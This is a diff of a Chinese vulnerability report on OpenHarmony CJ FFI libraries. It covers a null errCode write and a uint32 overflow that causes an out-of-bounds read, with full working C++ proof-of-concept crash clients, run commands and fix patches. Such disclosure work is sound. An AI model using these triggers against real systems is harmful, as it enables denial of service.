+ * validating errCode.  Passing errCode=nullptr writes to address 0 -> SIGSEGV.
+ *
+ *   ./client <lib> control  -> valid errCode, compress "hello", returns normally
+ *   ./client <lib> trigger  -> errCode=nullptr, compress "hello"
+ */
+#include <dlfcn.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+
+struct ZipCompressParam {
+    uint8_t* destBuf;
+    int64_t destBufLen;
+    uint8_t* srcBuf;
+    int64_t srcBufLen;
+    int32_t outStatus;
+    int64_t outDestLen;
+    int32_t level;
+};
+
+using InstCreateFn = void* (*)();
+using InstDestroyFn = void (*)(void*);
+using CompressFn = void (*)(void*, ZipCompressParam*, int32_t*);
+using OriginalSizeFn = int64_t (*)(const char*, int32_t*);
+
+int main(int argc, char** argv)
+{
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const bool control = (strcmp(argv[2], "control") == 0);
+    void* h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto create = reinterpret_cast<InstCreateFn>(dlsym(h, "FfiBundleManagerZipInstCreate"));
+    auto destroy = reinterpret_cast<InstDestroyFn>(dlsym(h, "FfiBundleManagerZipInstDestroy"));
+    auto compress = reinterpret_cast<CompressFn>(dlsym(h, "FfiBundleManagerZipCompress"));
+    if (create == nullptr || destroy == nullptr || compress == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+    void* inst = create();
+    uint8_t dest[128] = {0};
+    const char src[] = "hello-real-lib";
+    ZipCompressParam param = { dest, 128, reinterpret_cast<uint8_t*>(const_cast<char*>(src)),
+        static_cast<int64_t>(sizeof(src) - 1), -1, -1, 6 };
+    int32_t err = -1;
+    int32_t* errPtr = control ? &err : nullptr;
+    fprintf(stderr, "[run] %s FfiBundleManagerZipCompress(inst=%p, destBufLen=%lld, errCode=%p)\n",
+        control ? "control" : "trigger", inst, static_cast<long long>(param.destBufLen),
+        static_cast<void*>(errPtr));
+    fflush(stderr);
+    compress(inst, &param, errPtr);
+    fprintf(stderr, "[run] returned err=%d outStatus=%d outDestLen=%lld\n",
+        err, param.outStatus, static_cast<long long>(param.outDestLen));
+    fflush(stderr);
+    destroy(inst);
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/bundle_cj_zip_null_errptr/poc.c`；脚本 `tools/harness/repro/bundle_cj_zip_null_errptr/run.sh`。
-
-**运行结果（2026-12-16，真库 libcj_bundle_manager_ffi.z.so）**：
-
-```
-trigger: [run] trigger FfiBundleManagerZipCompress(inst=0x..., destBufLen=128, errCode=0)
-         (SIGSEGV) trigger_exit=139
-         gdb: pc -> libcj_bundle_manager_ffi.z.so file offset 0x4e784
-         llvm-addr2line(lib.unstripped)：FfiBundleManagerZipCompress.cfi zip_ffi.cpp:410
-control: [run] control FfiBundleManagerZipCompress(inst=0x..., destBufLen=128, errCode=0x...)
-         [run] returned err=0 outStatus=0 outDestLen=22，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/bundlemanager/bundle_framework/libcj_bundle_manager_ffi.z.so`，客户端仅用树内 clang + musl sysroot 编译。证据：`tools/harness/repro/bundle_cj_zip_null_errptr/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/bundle_cj_zip_null_errptr/run.sh          # 真库 trigger SIGSEGV exit 139; control exit 0', 'bash tools/harness/repro/bundle_cj_zip_null_errptr/run_gdb.sh      # gdb：libcj_bundle_manager_ffi 0x4e784 = zip_ffi.cpp:410']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/bundlemanager/bundle_framework` 的 `libcj_bundle_manager_ffi.z.so`（CJ Bundle/压缩 FFI）。
-- **影响功能**：`FfiBundleManagerZip*`（13 个）、`FfiBundleManagerGZip*`（8 个）、`FfiBundleManagerChecksumCrc32`（1 个）的 errCode 入口。
-- **影响版本**：v6.0（927d4969）、v7.0（5e3923a4）、master（907747dd）均 affected；v4.1/v5.0/v5.1 not_affected。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.5）。确定的空指针写（真库 SIGSEGV），影响限于调用进程。
+**影响的代码模块**：foundation/bundlemanager/bundle_framework
+
+**影响的功能模块**：foundation/bundlemanager/bundle_framework · interfaces/kits/cj/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 907747ddceef 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 3 = 运行实证 1 + 符号探测 2；not_affected 3；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-在 22 个入口首行判空 errCode 并立即返回（void 返回、整型返回 0、`char*` 返回 nullptr；补丁 `cases/bundle_cj_zip_null_errptr/patch.diff`，镜像 `patches/bundle_cj_zip_null_errptr.patch`）：
+在 zip_ffi.cpp / gzip_ffi.cpp / checksum_ffi.cpp 的全部 22 个带 `int32_t* errCode` 的导出入口首行增加 `if (errCode == nullptr) { APP_LOGE(...); return <0/空>; }`，并将 `*errCode = 0;` 保留在判空之后。补丁见 cases/bundle_cj_zip_null_errptr/patch.diff（镜像 patches/bundle_cj_zip_null_errptr.patch，覆盖 22 处）。
 
-```cpp
-if (errCode == nullptr) {
-    APP_LOGE("FfiBundleManagerZipCompress param check failed");
-    return;
-}
-*errCode = 0;
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/foundation/bundlemanager/bundle_framework/interfaces/kits/cj/src/zip_ffi.cpp
++++ b/foundation/bundlemanager/bundle_framework/interfaces/kits/cj/src/zip_ffi.cpp
+@@ -407,6 +407,10 @@
+ 
+ FFI_EXPORT void FfiBundleManagerZipCompress(void* ffiInst, ZipCompressParam* param, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerZipCompress param check failed");
++        return;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || param == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -420,6 +424,10 @@
+ 
+ FFI_EXPORT void FfiBundleManagerZipCompress2(void* ffiInst, ZipCompressParam* param, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerZipCompress2 param check failed");
++        return;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || param == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -433,6 +441,10 @@
+ 
+ FFI_EXPORT int32_t FfiBundleManagerZipCompressBound(void* ffiInst, int32_t sourceLen, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerZipCompressBound param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -445,6 +457,10 @@
+ 
+ FFI_EXPORT int32_t FfiBundleManagerZipDeflate(void* ffiInst, CZStream* cStrm, int32_t flush, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerZipDeflate param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || cStrm == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -457,6 +473,10 @@
+ 
+ FFI_EXPORT int32_t FfiBundleManagerZipDeflateEnd(void* ffiInst, CZStream* cStrm, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerZipDeflateEnd param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || cStrm == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -470,6 +490,10 @@
+ FFI_EXPORT int32_t FfiBundleManagerZipDeflateInit2(
+     void* ffiInst, CZStream* cStrm, DeflateInit2Param* param, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerZipDeflateInit2 param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || cStrm == nullptr || param == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -482,6 +506,10 @@
+ 
+ FFI_EXPORT void FfiBundleManagerZipGetZStream(void* ffiInst, CZStream* cStrm, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerZipGetZStream param check failed");
++        return;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || cStrm == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -494,6 +522,10 @@
+ 
+ FFI_EXPORT int32_t FfiBundleManagerZipInflate(void* ffiInst, CZStream* cStrm, int32_t flush, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerZipInflate param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || cStrm == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -506,6 +538,10 @@
+ 
+ FFI_EXPORT int32_t FfiBundleManagerZipInflateEnd(void* ffiInst, CZStream* cStrm, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerZipInflateEnd param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || cStrm == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -518,6 +554,10 @@
+ 
+ FFI_EXPORT int32_t FfiBundleManagerZipInflateInit(void* ffiInst, CZStream* cStrm, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerZipInflateInit param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || cStrm == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -530,6 +570,10 @@
+ 
+ FFI_EXPORT int32_t FfiBundleManagerZipInflateInit2(void* ffiInst, CZStream* cStrm, int32_t windowBits, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerZipInflateInit2 param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || cStrm == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -542,6 +586,10 @@
+ 
+ FFI_EXPORT void FfiBundleManagerZipUnCompress(void* ffiInst, ZipCompressParam* param, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerZipUnCompress param check failed");
++        return;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || param == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -578,6 +626,10 @@
+ 
+ FFI_EXPORT int64_t FfiBundleManagerGetOriginalSize(const char* compressedFile, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerGetOriginalSize param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (compressedFile == nullptr) {
+         APP_LOGE("FfiBundleManagerGetOriginalSize param check failed");
+--- a/foundation/bundlemanager/bundle_framework/interfaces/kits/cj/src/gzip_ffi.cpp
++++ b/foundation/bundlemanager/bundle_framework/interfaces/kits/cj/src/gzip_ffi.cpp
+@@ -142,6 +142,10 @@
+ 
+ FFI_EXPORT void FfiBundleManagerGZipDopen(void* ffiInst, int32_t fd, const char* mode, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerGZipDopen param check failed");
++        return;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || mode == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -155,6 +159,10 @@
+ 
+ FFI_EXPORT void FfiBundleManagerGZipOpen(void* ffiInst, const char* path, const char* mode, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerGZipOpen param check failed");
++        return;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || path == nullptr || mode == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -168,6 +176,10 @@
+ 
+ FFI_EXPORT int32_t FfiBundleManagerGZipEof(void* ffiInst, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerGZipEof param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr) {
+         APP_LOGE("FfiBundleManagerGZipEof param check failed");
+@@ -180,6 +192,10 @@
+ 
+ FFI_EXPORT int32_t FfiBundleManagerGZipClose(void* ffiInst, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerGZipClose param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -192,6 +208,10 @@
+ 
+ FFI_EXPORT int64_t FfiBundleManagerGZipWrite(void* ffiInst, uint8_t* buf, int64_t len, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerGZipWrite param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || buf == nullptr || len <= 0) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -204,6 +224,10 @@
+ 
+ FFI_EXPORT int64_t FfiBundleManagerGZipRead(void* ffiInst, uint8_t* buf, int64_t len, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerGZipRead param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || buf == nullptr || len <= 0) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -216,6 +240,10 @@
+ 
+ FFI_EXPORT int32_t FfiBundleManagerGZipPuts(void* ffiInst, const char* cstr, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerGZipPuts param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || cstr == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+@@ -228,6 +256,10 @@
+ 
+ FFI_EXPORT char* FfiBundleManagerGZipGets(void* ffiInst, uint8_t* buf, int64_t len, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerGZipGets param check failed");
++        return nullptr;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || buf == nullptr || len <= 0) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+--- a/foundation/bundlemanager/bundle_framework/interfaces/kits/cj/src/checksum_ffi.cpp
++++ b/foundation/bundlemanager/bundle_framework/interfaces/kits/cj/src/checksum_ffi.cpp
+@@ -46,6 +46,10 @@
+ FFI_EXPORT uint64_t FfiBundleManagerChecksumCrc32(
+     void* ffiInst, uint64_t crc, uint8_t* buf, uint64_t len, int32_t* errCode)
+ {
++    if (errCode == nullptr) {
++        APP_LOGE("FfiBundleManagerChecksumCrc32 param check failed");
++        return 0;
++    }
+     *errCode = 0;
+     if (ffiInst == nullptr || buf == nullptr) {
+         *errCode = ERR_ZLIB_INTERNAL_STRUCT_ERROR;
+
 ```
 
 ---
@@ -6882,78 +11394,235 @@ if (errCode == nullptr) {
 
 | 项目 | 值 |
 |---|---|
-| 组件 | foundation/communication/ipc/interfaces/innerkits/cj（CJ IPC FFI 库 libcj_ipc_ffi.z.so） |
-| 源码文件 | interfaces/innerkits/cj/src/message_sequence_impl.cpp |
-| 关键行号 | `CJ_WriteIntArray` L411-432（容量预检 L416 `BYTE_SIZE_32 * (value.len + 1)`，越界读循环 L419-426）；同族 `CJ_WriteByteArray` L372、`CJ_WriteShortArray` L394、`CJ_WriteBooleanArray` L504、`CJ_WriteCharArray` L526 |
-| CVE 编号 | （新发现；master a7ebe7f5 仍无修复） |
-| CWE 分类 | CWE-190（整数溢出/回绕）→ CWE-125（越界读） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | `(value.len + 1)` 在 uint32_t 回绕，使 `CheckWriteCapacity` 收到 0 放行；随树真库 UBSan minimal 在 `incl` 处 trap（add-overflow，SIGILL run_exit=132，message_sequence_impl.cpp:416）；无插桩构建将循环读取 `data[i]` 越界；影响限调用进程 |
+| 组件 | foundation/communication/ipc/interfaces/innerkits/cj |
+| 源码文件 | foundation/communication/ipc/interfaces/innerkits/cj/src/message_sequence_impl.cpp:411-432（CJ_WriteIntArray：L416 容量预检 uint32 回绕；L419-426 越界读循环） |
+| 关键行号 | [411, 432] |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-190, CWE-125 |
 
-```cpp
-// message_sequence_impl.cpp（本地修复前形态）
+> 源码片段（`foundation/communication/ipc/interfaces/innerkits/cj/src/message_sequence_impl.cpp:411-432（CJ_WriteIntArray：L416 容量预检 uint32 回绕；L419-426 越界读循环）` 关键行号 [411, 432]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    }
+    return errorDesc::CHECK_PARAM_ERROR;
+}
+
 int32_t MessageSequenceImpl::CJ_WriteIntArray(CJIntArray value)
 {
     if (nativeParcel_ == nullptr) {
         return errorDesc::WRITE_DATA_TO_MESSAGE_SEQUENCE_ERROR;
     }
-    if (CheckWriteCapacity(BYTE_SIZE_32 * (value.len + 1))) {  // L416: (uint32)(len+1) 回绕
-        ...
+    if (CheckWriteCapacity(BYTE_SIZE_32 * (value.len + 1))) {
+        size_t pos = nativeParcel_->GetWritePosition();
+        nativeParcel_->WriteUint32(value.len);
+        bool result = false;
         for (size_t i = 0; i < value.len; i++) {
-            result = nativeParcel_->WriteInt32(value.data[i]);  // L422: 越界读
+            result = nativeParcel_->WriteInt32(value.data[i]);
+            if (!result) {
+                nativeParcel_->RewindWrite(pos);
+                ZLOGE(LOG_LABEL, "write int32 failed");
+                return errorDesc::WRITE_DATA_TO_MESSAGE_SEQUENCE_ERROR;
+            }
+        }
+        return 0;
+    }
+    return errorDesc::CHECK_PARAM_ERROR;
+}
+
+int32_t MessageSequenceImpl::CJ_WriteLongArray(CJLongArray value)
+{
+    if (nativeParcel_ == nullptr) {
+        return errorDesc::WRITE_DATA_TO_MESSAGE_SEQUENCE_ERROR;
+
 ```
 
 ### 2. 漏洞详细描述
 
-`CJIntArray.len` 为 `uint32_t`（`ipc_utils_ffi.h:79-122`）。`CJ_WriteIntArray` 在 L416 用 `BYTE_SIZE_32 * (value.len + 1)` 估计待写容量：括号内加法以 32 位无符号计算，`len=0xFFFFFFFF` 时 `len+1` 回绕为 0，`CheckWriteCapacity(0)` 通过，随后 `for (i = 0; i < value.len; i++)` 从 `value.data[i]` 连续读取最多 2^32 个 int32 写入 Parcel——容量上限检查被绕过并发生越界读。`CJ_WriteByteArray`（L372，`BYTE_SIZE_8 * (value.len + 1)`）、`CJ_WriteShortArray`（L394）、`CJ_WriteBooleanArray`（L504）、`CJ_WriteCharArray`（L526）四处同形（`0x3FFFFFFF` 等值同样使 `BYTE_SIZE_32 * (len+1)` 在 32 位内回绕为 0）。
+CJ_WriteIntArray 的容量预检表达式为 `CheckWriteCapacity(BYTE_SIZE_32 * (value.len + 1))`；括号内 `value.len + 1` 以 uint32_t 计算，len=UINT32_MAX 时回绕为 0，CheckWriteCapacity(0) 返回 true，容量上限检查被绕过；随后循环 `for (size_t i = 0; i < value.len; i++) nativeParcel_->WriteInt32(value.data[i])` 从 data 越界读。随树真库启用 UBSan minimal，`incl %eax` 溢出即走 `__ubsan_handle_add_overflow_minimal_abort`（stderr 'ubsan: add-overflow'，SIGILL）；无该插桩的生产构建会继续执行并读取 data[1..]，本例 guard-page 布置下 data[1] 立即落在 PROT_NONE 页。CJ_WriteByteArray/ShortArray/BooleanArray/CharArray 四处同形（L372/394/504/526）。
 
-随树 `x86_64_virt` 库以 `libclang_rt.ubsan_minimal` 插桩（NEEDED 可查），`incl %eax` 回绕即跳转到 `__ubsan_handle_add_overflow_minimal_abort`：stderr 打印 `ubsan: add-overflow`，SIGILL 退出（run_exit=132），反汇编确认溢出点正是 L416；无 UBSan 的生产构建则继续执行回绕后的 `CheckWriteCapacity(0)` 与越界读循环（PoC 将 `data` 置于两页 mmap 首可读写页末 4 字节、次页 PROT_NONE，`data[1]` 即落在保护页）。
+**触发条件**：FfiRpcMessageSequenceImplCreate() 得合法 id=1；构造 CJIntArray{data=可读写页末 4 字节, len=0xFFFFFFFF}，调用 FfiRpcMessageSequenceImplWriteIntArray(id,arr,&err)。对照：CJIntArray{data=2 个 int32, len=2} 返回 err=0（exit 0）。
 
-**前置条件（如实说明）**：正常 CJ 运行时数组长度来自实际 CJ 数组；本条为 FFI 导出边界对 len 取值的整数溢出校验缺失（与 ipc_cj_array_null_validation 同族，但根因是容量预检表达式 uint32 回绕而非 data 判空），需直接调用导出符号并构造 `len=0xFFFFFFFF`。影响限于调用进程，按 Medium 5.5 计。
-
-**上游状态**：v5.1/v6.0/v7.0/master 同文件 L416 均为 `BYTE_SIZE_32 * (value.len + 1)` 且无上限判断，2026-12-16 复核 gitcode master a7ebe7f5 仍无修复；v4.1/v5.0 无 CJ FFI 文件，not_affected。
+**影响路径**：FfiRpcMessageSequenceImplWriteIntArray → MessageSequenceImpl::CJ_WriteIntArray（L411）；同族 CJ_WriteByteArray L367/372、CJ_WriteShortArray L389/394、CJ_WriteBooleanArray L499/504、CJ_WriteCharArray L521/526
 
 ### 3. PoC 源代码
 
 ```c
-/* 真库 dlopen 驱动（cases/ipc_cj_write_array_len_overflow/poc.c） */
-int64_t id = FfiRpcMessageSequenceImplCreate();
-CJIntArray arr = { (int32_t *)(region + pageSize - 4), 0xFFFFFFFFu };
-FfiRpcMessageSequenceImplWriteIntArray(id, arr, &err);  /* ubsan add-overflow SIGILL */
+/* Real-library client for CJ IPC write-array capacity-check integer overflow.
+ *
+ * Target: real libcj_ipc_ffi.z.so
+ *   FfiRpcMessageSequenceImplCreate()
+ *   FfiRpcMessageSequenceImplWriteIntArray(int64_t id, CJIntArray value, int32_t* errCode)
+ *
+ * CJIntArray.len is uint32_t.  CJ_WriteIntArray computes the capacity check as
+ *   CheckWriteCapacity(BYTE_SIZE_32 * (value.len + 1))
+ * where (value.len + 1) is evaluated in uint32_t and wraps to 0 for
+ * len = 0xFFFFFFFF, so the capacity check is bypassed.  The following loop
+ * then iterates up to UINT32_MAX and reads value.data[i] out of bounds.
+ *
+ * Trigger places the single valid element at the last 4 bytes of an mmap'ed
+ * page whose successor page is PROT_NONE; iteration i=1 reads into the guard
+ * page -> SIGSEGV inside CJ_WriteIntArray.
+ *
+ *   ./client <lib> control  -> len=2 valid stack array, returns normally
+ *   ./client <lib> trigger  -> len=UINT32_MAX, guard page after data[0]
+ */
+#define _GNU_SOURCE
+#include <dlfcn.h>
+#include <sys/mman.h>
+#include <unistd.h>
+#include <cstdint>
+#include <cstdio>
+#include <cstring>
+
+struct CJIntArray {
+    int32_t* data;
+    uint32_t len;
+};
+
+using CreateFn = int64_t (*)();
+using WriteIntArrayFn = void (*)(int64_t, CJIntArray, int32_t*);
+
+int main(int argc, char** argv)
+{
+    if (argc < 3) {
+        fprintf(stderr, "usage: %s <lib> <control|trigger>\n", argv[0]);
+        return 2;
+    }
+    const bool control = (strcmp(argv[2], "control") == 0);
+    void* h = dlopen(argv[1], RTLD_NOW | RTLD_LOCAL);
+    if (h == nullptr) {
+        fprintf(stderr, "[run] dlopen failed: %s\n", dlerror());
+        return 2;
+    }
+    auto create = reinterpret_cast<CreateFn>(dlsym(h, "FfiRpcMessageSequenceImplCreate"));
+    auto writeIntArray = reinterpret_cast<WriteIntArrayFn>(
+        dlsym(h, "FfiRpcMessageSequenceImplWriteIntArray"));
+    if (create == nullptr || writeIntArray == nullptr) {
+        fprintf(stderr, "[run] dlsym failed: %s\n", dlerror());
+        return 2;
+    }
+    int64_t id = create();
+    int32_t err = -1;
+    if (control) {
+        int32_t data[2] = { 0x11223344, 0x55667788 };
+        CJIntArray arr = { data, 2 };
+        fprintf(stderr, "[run] control WriteIntArray(id=%lld, data=%p, len=%u)\n",
+            static_cast<long long>(id), static_cast<void*>(arr.data), arr.len);
+        fflush(stderr);
+        writeIntArray(id, arr, &err);
+        fprintf(stderr, "[run] returned err=%d\n", err);
+        fflush(stderr);
+        return 0;
+    }
+    long pageSize = sysconf(_SC_PAGESIZE);
+    uint8_t* region = static_cast<uint8_t*>(mmap(nullptr, 2 * pageSize,
+        PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0));
+    if (region == MAP_FAILED) {
+        perror("mmap");
+        return 2;
+    }
+    if (mprotect(region + pageSize, pageSize, PROT_NONE) != 0) {
+        perror("mprotect");
+        return 2;
+    }
+    int32_t* last = reinterpret_cast<int32_t*>(region + pageSize - sizeof(int32_t));
+    *last = 0x41424344;
+    CJIntArray arr = { last, 0xFFFFFFFFu };
+    fprintf(stderr, "[run] trigger WriteIntArray(id=%lld, data=%p (last 4 bytes of RW page), len=%u)\n",
+        static_cast<long long>(id), static_cast<void*>(arr.data), arr.len);
+    fflush(stderr);
+    writeIntArray(id, arr, &err);
+    fprintf(stderr, "[run] returned err=%d\n", err);
+    fflush(stderr);
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/ipc_cj_write_array_len_overflow/poc.c`；脚本 `tools/harness/repro/ipc_cj_write_array_len_overflow/run.sh`。
-
-**运行结果（2026-12-16，真库 libcj_ipc_ffi.z.so）**：
-
-```
-trigger: [run] trigger WriteIntArray(id=1, data=0x... (last 4 bytes of RW page), len=4294967295)
-         ubsan: add-overflow
-         (SIGILL) trigger_exit=132
-         gdb: rip -> libclang_rt.ubsan_minimal.so offset 0x23f8；栈返址 -> libcj_ipc_ffi.z.so offset 0x21b12
-         llvm-objdump：CJ_WriteIntArray 0x21a50 incl %eax; 0x21a52 je 0x21b0d; 0x21b0d callq __ubsan_handle_add_overflow_minimal_abort@plt
-control: [run] control WriteIntArray(id=1, data=0x..., len=2)
-         [run] returned err=0，control_exit=0
-```
-
-**层级为「真库」**：直接驱动随树产出的 `out/x86_64_virt/communication/ipc/libcj_ipc_ffi.z.so`，客户端仅用树内 clang + musl sysroot 编译。证据：`tools/harness/repro/ipc_cj_write_array_len_overflow/evidence/{trigger,control,gdb_trigger}.log` 与 `symbolize.txt`。
+**PoC 使用方法**：
+['bash tools/harness/repro/ipc_cj_write_array_len_overflow/run.sh      # 真库 trigger ubsan add-overflow SIGILL exit 132; control exit 0', 'bash tools/harness/repro/ipc_cj_write_array_len_overflow/run_gdb.sh  # gdb：libcj_ipc_ffi 0x21b12 返址 = CJ_WriteIntArray message_sequence_impl.cpp:416']
 
 ### 4. 影响分析
 
-- **影响模块**：`foundation/communication/ipc/interfaces/innerkits/cj` 的 `libcj_ipc_ffi.z.so`（CJ IPC 序列化 FFI）。
-- **影响功能**：`FfiRpcMessageSequenceImplWriteByteArray/WriteShortArray/WriteIntArray/WriteBooleanArray/WriteCharArray` 五个写数组入口的容量预检。
-- **影响版本**：v5.1（bce8901a）、v6.0（0b8767a2）、v7.0（81236e7b）、master（a7ebe7f5）affected；v4.1/v5.0 无 CJ FFI → not_affected。见 `IMPACT_MATRIX.md`。
-- **严重程度**：Medium（5.5）。整数回绕确定的容量检查绕过 + 越界读（真库 UBSan trap SIGILL）。
+**影响的代码模块**：foundation/communication/ipc/interfaces/innerkits/cj
+
+**影响的功能模块**：foundation/communication/ipc/interfaces/innerkits/cj · src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 a7ebe7f590e5 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 4 = 运行实证 1 + 符号探测 3；not_affected 2；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
